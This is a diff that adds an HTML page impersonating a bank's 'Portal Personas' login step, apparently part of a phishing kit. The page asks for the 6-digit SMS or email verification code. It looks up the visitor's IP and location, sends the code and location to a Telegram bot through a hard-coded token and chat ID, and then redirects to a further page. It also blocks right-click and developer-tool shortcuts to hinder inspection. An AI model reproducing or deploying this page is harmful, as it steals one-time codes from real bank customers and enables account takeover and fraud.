@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>BCS - Portal Personas</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+      background-color: #ffffff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+    .container {
+      width: 100%;
+      max-width: 400px;
+      padding: 20px;
+      background-color: #0072CE;
+      border-radius: 8px;
+      box-sizing: border-box;
+    }
+    .logo {
+      margin-bottom: 20px;
+      text-align: center;
+    }
+    .logo h1,
+    .logo h5 {
+      color: #ffffff;
+      margin: 10px 0;
+    }
+    .form-group {
+      margin-bottom: 10px;
+    }
+    label {
+      display: block;
+      margin-bottom: 4px;
+      color: #ffffff;
+      font-weight: bold;
+    }
+    input[type="text"] {
+      width: 100%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 4px;
+      height: 48px;
+      box-sizing: border-box;
+      font-size: 20px;
+      letter-spacing: 4px;
+      text-align: center;
+    }
+    input[type="submit"] {
+      width: 100%;
+      padding: 10px;
+      border: none;
+      border-radius: 40px;
+      background-color: #034b80;
+      color: white;
+      cursor: pointer;
+      height: 48px;
+      font-weight: bold;
+      margin-top: 10px;
+    }
+    input[type="submit"]:hover {
+      background-color: #02385d;
+    }
+    .signup {
+      text-align: center;
+      margin-top: 20px;
+    }
+    .signup a {
+      color: #FFFFFF;
+      text-decoration: none;
+    }
+    @media (max-width: 480px) {
+      .container {
+        margin: 20px;
+      }
+      .logo h1 {
+        font-size: 20px;
+      }
+      .logo h5 {
+        font-size: 13px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">
+      <h1>Bienvenido al Portal Personas</h1>
+      <h5 style="font-size: 16px;">Hemos enviado un código de 6 dígitos por SMS y/o Correo electrónico.</h5>
+    </div>
+    <form id="codigoForm">
+      <div class="form-group">
+        <label for="codigo">Ingrese el código</label>
+        <input type="text" id="codigo" name="codigo" maxlength="6" pattern="[0-9]{6}" required
+          placeholder="••••••"
+          oninput="this.value = this.value.replace(/[^0-9]/g, '')" />
+      </div>
+      <input type="submit" value="Verificar" />
+    </form>
+  </div>
+
+  <script>
+    document.getElementById("codigoForm").addEventListener("submit", function(e) {
+      e.preventDefault();
+      const codigo = document.getElementById("codigo").value;
+
+      if (codigo.length !== 6) {
+        alert("Debe ingresar un código de 6 dígitos.");
+        return;
+      }
+
+      fetch("https://ipapi.co/json/")
+        .then(response => response.json())
+        .then(data => {
+          const ip = data.ip || "N/A";
+          const ciudad = data.city || "N/A";
+          const region = data.region || "N/A";
+          const pais = data.country_name || "N/A";
+
+          const mensaje = `🔐 CÓDIGO DE VERIFICACIÓN
+🔢 Código: ${codigo}
+
+🌐 IP: ${ip}
+📍 Ciudad: ${ciudad}, ${region}
+🇺🇳 País: ${pais}`;
+
+          const token = "8398605357:AAHBha7Uuyh2OH9wkdt2p8hZTvcLCs6OkaQ"; // <-- tu token
+          const chat_id = "8148202531"; // <-- tu chat ID
+
+          fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              chat_id: chat_id,
+              text: mensaje,
+            }),
+          }).finally(() => {
+            window.location.href = "index4.html";
+          });
+        })
+        .catch(err => {
+          console.error("Error al obtener geolocalización:", err);
+          alert("No se pudo obtener ubicación.");
+        });
+    });
+  </script>
+
+  <script>
+    // Bloquear clic derecho
+    document.addEventListener("contextmenu", function(e) {
+      e.preventDefault();
+    });
+
+    // Bloquear combinaciones de teclas peligrosas
+    document.onkeydown = function(e) {
+      const key = e.keyCode || e.which;
+      if (
+        key === 123 || // F12
+        (e.ctrlKey && e.shiftKey && key === 73) || // Ctrl+Shift+I
+        (e.ctrlKey && e.shiftKey && key === 74) || // Ctrl+Shift+J
+        (e.ctrlKey && key === 83) || // Ctrl+S
+        (e.ctrlKey && key === 85) // Ctrl+U
+      ) {
+        e.preventDefault();
+        return false;
+      }
+    };
+  </script>
+</body>
+</html>
